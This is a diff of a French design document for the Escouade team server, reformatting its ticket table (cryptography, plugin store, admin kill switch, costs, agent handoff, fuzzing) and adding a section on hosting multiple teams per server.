-| TS-14 | Le store privé : publication par un client (contrôles, double compilation), clé de l'équipe bornée à son espace de noms, refus de `dev.escouade.*` et des espaces déjà pris, liste de révocation de l'équipe, politique d'installation. **Fait (ESC-579), en C13-A** : la clé (minisign, scellée par un mot de passe, sa clé de secours) dans `crates/escouade-team/src/signing.rs`, le flux du store (la clé et l'espace déclarés, les propositions, les versions signées, la liste de révocation) dans `plugins.rs` (son `README.md`, « Le store de plugins privés »), les contrôles et la double compilation dans `escouade-plugin team-check` (`crates/escouade-plugin-cli/src/team.rs`), les refus en dur et l'origine `team` d'un plugin installé dans `escouade-plugins` (`team.rs`), le cœur dans `src-tauri/src/teamplugins.rs`, les écrans « Plugins » de la fenêtre des équipes (`src/components/team/TeamPlugins.svelte`) et « Équipe » de la vue Plugins (`src/components/plugins/TeamStore.svelte`) ; page de spec « Le store de plugins privés ». **Reste** : une archive plus grosse que la borne des fichiers du serveur (25 Mo d'office) ne part pas | TS-5, TS-13 | 7 j |
-| **Retenus** | | | |
-| TS-15 | Le coupe-circuit : entrée signée, application dans la seconde, bande, levée, « sans contact depuis N heures ». **Fait (ESC-546)** : `crates/escouade-team/src/breaker.rs` (son `README.md`, « Le coupe-circuit »), un flux scellé de l'équipe comme la liste des projets, chaque entrée signée par un administrateur et numérotée par un `serial` (un membre, une signature forgée ou un `serial` rejoué refusés par chaque poste, un membre refusé aussi par le serveur) ; le cœur dans `src-tauri/src/team_breakers.rs` et `teams_breakers.rs` : une restriction de rang 5 du verrou (`LockedBy::Breaker`, `denies` des harness, des modèles et des plugins, `halt` pour tous les agents), lue en premier à chaque lecture de l'équipe (environ 110 ms mesurés jusqu'à l'arrêt de l'agent de l'autre poste), relue avant tout démarrage d'un agent d'équipe quand le serveur était absent, et la stratégie `team.maxOfflineHours` ; un plugin coupé est « Désactivé » (désinstallé si l'administrateur le dit) ; la bande `BreakerBand.svelte`, l'écran `TeamBreakers.svelte` de la fenêtre des équipes ; l'e2e `tests/e2e/team-breaker.spec.ts` ; page de spec « Le coupe-circuit de l'administrateur » | TS-2, TS-11 | 3 j |
-| TS-16 | Le tableau des coûts et des quotas : totaux horaires chiffrés pour les administrateurs, tableau, budgets et alertes, pilote auto arrêté au-delà, ce que voit chaque membre de lui. **Fait (ESC-547)** : la clé des administrateurs (une paire HPKE à part, enveloppée pour leurs appareils, tournée dès qu'un appareil enveloppé n'est plus le leur) dans `crates/escouade-team-crypto/src/costkey.rs`, les deux flux (la clé, les totaux), la file hors ligne et le résumé du mois dans `crates/escouade-team/src/costs.rs` (son `README.md`, « Les coûts de l'équipe »), le cœur dans `src-tauri/src/teamcosts.rs` (les totaux depuis les Stats, le grain C15 dit avant le premier envoi à son nom, les budgets `costs.*` du fichier d'équipe pesés avant un lancement, le pilote auto arrêté au-delà, l'alerte dans la boîte « À toi » de l'administrateur), l'écran « Coûts » de la fenêtre des équipes (`src/components/team/TeamCosts.svelte`) ; page de spec « Les coûts et les quotas de l'équipe » | TS-5 | 5 j |
-| TS-17b | La reprise native d'une session de Claude Code passée (C16-B), la passation d'ESC-88 en repli. **Fait (ESC-607)** : voir le §11 ; `src-tauri/src/sessioncopy.rs` (réécriture, vérification, dépôt), `SessionCopy` dans `crates/escouade-team/src/handoff.rs`, le repli au premier tour dans `teamhandoff.rs` ; essai réel `real_session_copy` derrière `ESCOUADE_REAL_SESSION_COPY`. Reste l'essai à deux comptes (a-24) | TS-17, TS-0c | 2 h d'agent |
-| TS-17 | Passer un agent à un collègue : prise transférée, push au geste, travail non commité, conversation chiffrée, passation d'ESC-88 chez le collègue ; vers une machine en mode serveur. **Fait (ESC-548), en C16-A** : la prise passée par le serveur (`hand`, `withdraw`, colonne `handed_by`, bail de 14 jours), l'offre au journal du projet et le dépôt chiffré dans `crates/escouade-team/src/handoff.rs` (son `README.md`, « Passer un agent »), le cœur dans `src-tauri/src/teamhandoff.rs`, la fenêtre `src/components/board/TeamHandoffModal.svelte` et la carte, la boîte « À toi » (source `handoff`) ; une machine en mode serveur le dit dans le projet et prend seule ce qu'on lui passe. **Reste** : le refus d'un passage par qui le reçoit ; un projet de plusieurs dépôts | TS-6, TS-0c | 5 j |
-| **Qualité et docs** | | | |
-| TS-18 | L'e2e serveur et deux clients en CI ; le fuzzing du journal et des opérations. **Fait (ESC-519)** : la part « team server » des e2e et `tests/e2e/team-journey.spec.ts`, PostgreSQL exigé dans `linux-rust`, `fuzz/` à la racine (13 cibles, des propriétés, des graines dont les vecteurs de la crypto), une passe courte dans la CI et une longue par `fuzz.yml`, un test par borne du serveur (`tests/bounds.rs`), des tests de propriété (horloge hybride, fusion à trois voies, bornes croisées) ; le §14 dit ce que la CI tient et comment lancer le fuzzing chez soi | TS-6 | 4 j |
-| TS-19 | Les pages du site : installer le serveur d'équipe, le guide du RSSI (ce que voit le serveur, les stratégies, le piège du hook), la FAQ « Où vont mes données ? » | TS-13 | 3 j |
-| TS-20 | L'audit externe de la cryptographie et du journal, avant de dire le serveur stable (à confier par l'utilisateur à des auditeurs, pas un ticket d'agent) | TS-3, TS-13 | — |
-| **Pistes** | | | |
-| TS-21 | Étude : l'audit vers un SIEM (événements, formats, sources). **Faite (ESC-580)** : `docs/TEAM-AUDIT.md`, page de spec « L'audit vers un SIEM » ; choix A1 à A8 tranchés le 2026-11-21 (§15.3), tickets AU-1 à AU-6 écrits (ESC-608, 609, 610, 612, 614, 617 ; environ 14 h d'agent). **Fait** (AU-1 à AU-6, jusqu'à ESC-617 le 2026-12-03 : les guides du site et l'essai contre Splunk et Elastic ; Sentinel et Datadog à essayer par l'utilisateur) | TS-13 | 2 j |
-| TS-22 | L'Overseer d'équipe, avec `docs/OVERSEER.md`. **Fait** : l'étude (ESC-580, `docs/TEAM-OVERSEER.md`, page de spec « L'Overseer d'équipe » ; choix O1 à O8 tranchés le 2026-11-21, §15.3), puis OE-1 à OE-6 construits (ESC-606, 611, 613, 615, 616, 618 : le rôle de service, le bail, l'Overseer sur la machine, le fil et son écran, ses bornes, la cohabitation et la reprise du bail). Reste l'essai sur une vraie machine, à l'utilisateur | TS-6, Overseer | 2 j |
+| Ticket               | Contenu                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    | Après                      | Coût        |
+| -------------------- | ---------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- | -------------------------- | ----------- |
+| **Essais**           |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-0a                | Une maquette de la cryptographie dans une crate à part : journal signé, enveloppes HPKE, invitation par MAC, fourche détectée ; avec des vecteurs de test. **Fait (ESC-453), en MLS (C9-B)** : `crates/escouade-team-crypto`, son `README.md` dit ce que fait MLS, ce qui reste à nous et les points pour l'audit                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                          | —                          | 4 j         |
+| TS-0b                | La lecture des stratégies du poste sur les trois systèmes : registre `Policies`, `CFPreferencesAppValueIsForced` avec un profil installé, `/etc`. **Fait (ESC-454)** : `crates/escouade-policy`, sans profil ni GPO réels ; son `README.md` dit ce qui a été vérifié sur chaque système et ce qui reste aux essais de TS-12                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                | —                          | 2 j         |
+| TS-0c                | La reprise d'une session de harness copiée sur un autre poste (Claude Code, Codex), chemins réécrits. **Fait (ESC-581)** : `docs/TEAM-SESSION-COPY.md` ; la copie réécrite se reprend avec Claude Code, et Codex retrouve la sienne, mais sa réponse n'a pas pu être obtenue (modèles refusés) ; recommandation : C16-B pour Claude Code, la passation en repli                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | —                          | 2 j         |
+| **Socle**            |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-1                 | `escouade-team-server` : axum, SQLite et PostgreSQL, fichiers sur disque et S3, WebSocket, poignée de main des versions, authentification par défi signé, Docker et systemd, `init`, `/healthz`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | TS-0a                      | 6 j         |
+| TS-2                 | La crate `escouade-team` : clés d'appareil au trousseau, journal signé des membres (vérification, fourche, retour en arrière), clés d'équipe et de projet par époque, rotation, révocation                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | TS-0a                      | 8 j         |
+| TS-3                 | Créer une équipe (genèse, empreinte, clé de secours), inviter (le secret après le `#`, `escouade://team/join`), ajouter un appareil par QR code et par code court (PAKE), séquestre en option. **Fait (ESC-461)** : dans `crates/escouade-team` (son `README.md`, « L'entrée dans l'équipe »), branché dans le cœur (`src-tauri/src/teams.rs`), les écrans dans `src/components/team`                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | TS-1, TS-2                 | 6 j         |
+| TS-4                 | L'équipe comme espace dans le client : Réglages › Équipe (membres, appareils, rôles, empreinte)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | TS-3, espaces de REMOTE.md | 4 j         |
+| **Kanban**           |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-5                 | La synchronisation : journal d'opérations chiffrées et signées, copie locale SQLite, file d'envoi hors ligne, horloge hybride, instantanés. **Fait (ESC-466)** : dans `crates/escouade-team` (son `README.md`, « La synchronisation des projets »), `hlc.rs`, `ops.rs` et `project.rs` d'`escouade-team-crypto` (un groupe MLS par projet gardé à quelques membres), commits de projet et instantanés au serveur ; page de spec « La synchronisation des projets »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                         | TS-2                       | 8 j         |
+| TS-6                 | Le Kanban d'équipe en direct : prise atomique (bail, jeton de prise), clés communes, conflits champ par champ, pilote auto (C11), MCP                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | TS-5                       | 6 j         |
+| TS-7                 | « Rattacher à l'équipe » : import des tickets partagés (ids gardés), clé `team` de `.escouade.yml`, invitation proposée à l'ouverture d'un dépôt rattaché                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                  | TS-6                       | 3 j         |
+| TS-8                 | Les projets de l'équipe, clonables d'un clic : la liste chiffrée, l'assistant prérempli, la reconnaissance d'un clone existant. **Fait (ESC-480)** : `crates/escouade-team/src/catalog.rs` (son `README.md`, « Les projets de l'équipe »), le cœur dans `src-tauri/src/team_projects.rs` et `teams_catalog.rs`, l'écran `src/components/team/TeamProjects.svelte` et le clone de l'assistant `TeamClone.svelte` ; page de spec « Les projets de l'équipe »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | TS-5                       | 3 j         |
+| **Docs et mémoire**  |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-9                 | La spec, les décisions et les documents sur le serveur : fichiers chiffrés, brouillon de ticket versé à la validation, index et vecteurs locaux, choix par projet (C4), import. **Fait (ESC-482)** : le cœur dans `src-tauri/src/teamdocs.rs` (la copie sur le poste, le passage, les conflits, l'import et le choix), la crate `escouade-team` (son `README.md`, « Les docs d'un projet d'équipe » : les versions et leur base, le compteur des numéros dans l'ordre du journal, les documents chiffrés) ; page de spec « Les docs d'un projet d'équipe »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                 | TS-5                       | 8 j         |
+| TS-10                | La mémoire d'équipe : provenance signée, validation des souvenirs d'agent, marquage au MCP, quarantaine et retrait en masse, refus des secrets. **Fait (ESC-518)** : le cœur dans `src-tauri/src/teammemory.rs` (un objet du journal des docs de TS-9 par écriture, la provenance vérifiée contre la signature, la quarantaine par règle au journal), les outils MCP dans `src-tauri/src/mcp/memory.rs`, les écrans `src/components/settings/TeamMemory.svelte` et `src/components/board/TicketMemories.svelte` ; la crate `escouade-team` (son `README.md`, « La mémoire d'équipe ») ; page de spec « La mémoire d'équipe »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                               | TS-9                       | 5 j         |
+| **Réglages imposés** |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-11                | Le moteur des couches et le verrou : six rangs, bornes croisées, `locked_by` dans le registre des réglages, refus du cœur (fenêtre, MCP, export), affichage grisé avec qui l'impose. **Fait (ESC-455)** : `src-tauri/src/locks.rs` et sa table de sept clés, le rang 6 lu au démarrage, le rang 5 injectable et vide ; page de spec « Réglages imposés »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | —                          | 5 j         |
+| TS-12                | Les stratégies du poste : la liste unique, l'ADMX et ses ADML (fr, en), le profil MDM et son manifeste, `/etc/escouade/policies`, relues à chaud, l'enrôlement ; la page du site pour les services informatiques                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           | TS-0b, TS-11               | 5 j         |
+| TS-13                | Le `.escouade.yml` d'équipe : format (`defaults`, `enforced`, `proposed`), signature et quorum (C12), sortes de clés, chaîne des versions, bande du diff et historique, accord des clés sensibles, relecture des exécutables sur chaque poste. **Fait (ESC-471)** : `crates/escouade-team/src/settings.rs` (son `README.md`, « Le .escouade.yml d’équipe »), le cœur dans `src-tauri/src/team_settings.rs` et `teams_settings.rs` ; les clés sont celles de la liste unique et du `.escouade.yml` du dépôt, écrites pointées (`permissions.modes`) ; page de spec « Le .escouade.yml d’équipe »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            | TS-2, TS-11                | 6 j         |
+| **Store privé**      |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-14                | Le store privé : publication par un client (contrôles, double compilation), clé de l'équipe bornée à son espace de noms, refus de `dev.escouade.*` et des espaces déjà pris, liste de révocation de l'équipe, politique d'installation. **Fait (ESC-579), en C13-A** : la clé (minisign, scellée par un mot de passe, sa clé de secours) dans `crates/escouade-team/src/signing.rs`, le flux du store (la clé et l'espace déclarés, les propositions, les versions signées, la liste de révocation) dans `plugins.rs` (son `README.md`, « Le store de plugins privés »), les contrôles et la double compilation dans `escouade-plugin team-check` (`crates/escouade-plugin-cli/src/team.rs`), les refus en dur et l'origine `team` d'un plugin installé dans `escouade-plugins` (`team.rs`), le cœur dans `src-tauri/src/teamplugins.rs`, les écrans « Plugins » de la fenêtre des équipes (`src/components/team/TeamPlugins.svelte`) et « Équipe » de la vue Plugins (`src/components/plugins/TeamStore.svelte`) ; page de spec « Le store de plugins privés ». **Reste** : une archive plus grosse que la borne des fichiers du serveur (25 Mo d'office) ne part pas                                     | TS-5, TS-13                | 7 j         |
+| **Retenus**          |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-15                | Le coupe-circuit : entrée signée, application dans la seconde, bande, levée, « sans contact depuis N heures ». **Fait (ESC-546)** : `crates/escouade-team/src/breaker.rs` (son `README.md`, « Le coupe-circuit »), un flux scellé de l'équipe comme la liste des projets, chaque entrée signée par un administrateur et numérotée par un `serial` (un membre, une signature forgée ou un `serial` rejoué refusés par chaque poste, un membre refusé aussi par le serveur) ; le cœur dans `src-tauri/src/team_breakers.rs` et `teams_breakers.rs` : une restriction de rang 5 du verrou (`LockedBy::Breaker`, `denies` des harness, des modèles et des plugins, `halt` pour tous les agents), lue en premier à chaque lecture de l'équipe (environ 110 ms mesurés jusqu'à l'arrêt de l'agent de l'autre poste), relue avant tout démarrage d'un agent d'équipe quand le serveur était absent, et la stratégie `team.maxOfflineHours` ; un plugin coupé est « Désactivé » (désinstallé si l'administrateur le dit) ; la bande `BreakerBand.svelte`, l'écran `TeamBreakers.svelte` de la fenêtre des équipes ; l'e2e `tests/e2e/team-breaker.spec.ts` ; page de spec « Le coupe-circuit de l'administrateur » | TS-2, TS-11                | 3 j         |
+| TS-16                | Le tableau des coûts et des quotas : totaux horaires chiffrés pour les administrateurs, tableau, budgets et alertes, pilote auto arrêté au-delà, ce que voit chaque membre de lui. **Fait (ESC-547)** : la clé des administrateurs (une paire HPKE à part, enveloppée pour leurs appareils, tournée dès qu'un appareil enveloppé n'est plus le leur) dans `crates/escouade-team-crypto/src/costkey.rs`, les deux flux (la clé, les totaux), la file hors ligne et le résumé du mois dans `crates/escouade-team/src/costs.rs` (son `README.md`, « Les coûts de l'équipe »), le cœur dans `src-tauri/src/teamcosts.rs` (les totaux depuis les Stats, le grain C15 dit avant le premier envoi à son nom, les budgets `costs.*` du fichier d'équipe pesés avant un lancement, le pilote auto arrêté au-delà, l'alerte dans la boîte « À toi » de l'administrateur), l'écran « Coûts » de la fenêtre des équipes (`src/components/team/TeamCosts.svelte`) ; page de spec « Les coûts et les quotas de l'équipe »                                                                                                                                                                                                | TS-5                       | 5 j         |
+| TS-17b               | La reprise native d'une session de Claude Code passée (C16-B), la passation d'ESC-88 en repli. **Fait (ESC-607)** : voir le §11 ; `src-tauri/src/sessioncopy.rs` (réécriture, vérification, dépôt), `SessionCopy` dans `crates/escouade-team/src/handoff.rs`, le repli au premier tour dans `teamhandoff.rs` ; essai réel `real_session_copy` derrière `ESCOUADE_REAL_SESSION_COPY`. Reste l'essai à deux comptes (a-24)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                   | TS-17, TS-0c               | 2 h d'agent |
+| TS-17                | Passer un agent à un collègue : prise transférée, push au geste, travail non commité, conversation chiffrée, passation d'ESC-88 chez le collègue ; vers une machine en mode serveur. **Fait (ESC-548), en C16-A** : la prise passée par le serveur (`hand`, `withdraw`, colonne `handed_by`, bail de 14 jours), l'offre au journal du projet et le dépôt chiffré dans `crates/escouade-team/src/handoff.rs` (son `README.md`, « Passer un agent »), le cœur dans `src-tauri/src/teamhandoff.rs`, la fenêtre `src/components/board/TeamHandoffModal.svelte` et la carte, la boîte « À toi » (source `handoff`) ; une machine en mode serveur le dit dans le projet et prend seule ce qu'on lui passe. **Reste** : le refus d'un passage par qui le reçoit ; un projet de plusieurs dépôts                                                                                                                                                                                                                                                                                                                                                                                                                   | TS-6, TS-0c                | 5 j         |
+| **Qualité et docs**  |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-18                | L'e2e serveur et deux clients en CI ; le fuzzing du journal et des opérations. **Fait (ESC-519)** : la part « team server » des e2e et `tests/e2e/team-journey.spec.ts`, PostgreSQL exigé dans `linux-rust`, `fuzz/` à la racine (13 cibles, des propriétés, des graines dont les vecteurs de la crypto), une passe courte dans la CI et une longue par `fuzz.yml`, un test par borne du serveur (`tests/bounds.rs`), des tests de propriété (horloge hybride, fusion à trois voies, bornes croisées) ; le §14 dit ce que la CI tient et comment lancer le fuzzing chez soi                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                | TS-6                       | 4 j         |
+| TS-19                | Les pages du site : installer le serveur d'équipe, le guide du RSSI (ce que voit le serveur, les stratégies, le piège du hook), la FAQ « Où vont mes données ? »                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                           | TS-13                      | 3 j         |
+| TS-20                | L'audit externe de la cryptographie et du journal, avant de dire le serveur stable (à confier par l'utilisateur à des auditeurs, pas un ticket d'agent)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                    | TS-3, TS-13                | —           |
+| **Pistes**           |                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                            |                            |             |
+| TS-21                | Étude : l'audit vers un SIEM (événements, formats, sources). **Faite (ESC-580)** : `docs/TEAM-AUDIT.md`, page de spec « L'audit vers un SIEM » ; choix A1 à A8 tranchés le 2026-11-21 (§15.3), tickets AU-1 à AU-6 écrits (ESC-608, 609, 610, 612, 614, 617 ; environ 14 h d'agent). **Fait** (AU-1 à AU-6, jusqu'à ESC-617 le 2026-12-03 : les guides du site et l'essai contre Splunk et Elastic ; Sentinel et Datadog à essayer par l'utilisateur)                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                      | TS-13                      | 2 j         |
+| TS-22                | L'Overseer d'équipe, avec `docs/OVERSEER.md`. **Fait** : l'étude (ESC-580, `docs/TEAM-OVERSEER.md`, page de spec « L'Overseer d'équipe » ; choix O1 à O8 tranchés le 2026-11-21, §15.3), puis OE-1 à OE-6 construits (ESC-606, 611, 613, 615, 616, 618 : le rôle de service, le bail, l'Overseer sur la machine, le fil et son écran, ses bornes, la cohabitation et la reprise du bail). Reste l'essai sur une vraie machine, à l'utilisateur                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                             | TS-6, Overseer             | 2 j         |
 
 **En tout** : environ 110 jours d'agent, soit environ 22 semaines, sans l'audit externe. C'est plus que le redesign de la 2.0.
 
 **Choix C17 : ce qui entre dans la 2.3.**
+
 - **A. Tout le chantier.** Coût : environ 110 j, ce qui repousse la 2.3 de plusieurs mois, avec l'Overseer et le mode serveur à côté.
 - **B. Le cœur du serveur en 2.3** : les essais, le socle, le Kanban, les docs et la mémoire, les réglages imposés, l'e2e et les pages du site, soit environ 90 j. Le store privé, le coupe-circuit, les coûts et le passage d'un agent (environ 20 j) viennent dans une version suivante.
 - **C. Les stratégies du poste seules en 2.3** (TS-0b, TS-11, TS-12 : environ 12 j), le serveur ensuite. Elles servent déjà aux entreprises sans serveur.
@@ -973,9 +1017,14 @@ Le socle s'appuie sur la fondation du mode serveur (`docs/REMOTE.md`) pour le tr
 **Recommandation : B**, avec TS-11 et TS-12 lancés tôt, en parallèle du socle : ils sont la partie C, et peuvent sortir avant le reste si le serveur prend du retard.
 
 **Ce que coûtent les options écartées**, pour comparer :
+
 - sans bout en bout (C10-C) : environ 15 j de moins ;
 - les deux modes au choix (C10-B) : environ 10 j de plus que A ;
 - MLS (C9-B) : environ 10 j de plus ;
 - des CRDT partout (C2-B) : environ 6 j de plus ;
 - l'annuaire OIDC et SCIM (C3-B) : environ 8 j de plus ;
 - la reprise native d'une session (C16-B) : environ 2 j par harness.
+
+## 17. Plusieurs équipes par serveur (ESC-857)
+
+L'étude du 2026-12-11 est dans [`TEAM-MULTI.md`](TEAM-MULTI.md). Elle fait porter à un serveur d'équipe autant d'équipes qu'on veut : un compte par personne et par serveur, des rôles du serveur (propriétaire, opérateurs) au-dessus des rôles par équipe, un code d'équipe qui prouve l'équipe sans faire entrer personne, et une demande liée au code par un MAC, qu'un administrateur fait entrer en un clic (les six mots du nouveau venu en option par équipe, « Vérifier chaque arrivée »). Elle passe le protocole d'équipe en version 2 (l'équipe dans le chemin, plus de jeton d'`init`) retire la console de l'installation des deux sortes de serveurs, et SSH pour les joindre ou les installer (https seul, l'API de Coolify seule pour installer). https y est obligatoire : sans domaine, le serveur tient son propre certificat, épinglé sur preuve et renouvelé par une rotation signée (§4.5 de l'étude). Une fois ses choix tranchés et ses tickets (MT-0 à MT-12, EX-0 à EX-6) faits, §2.6, §3.3, §3.8 et §14 de ce document seront mis au protocole 2 (MT-12).
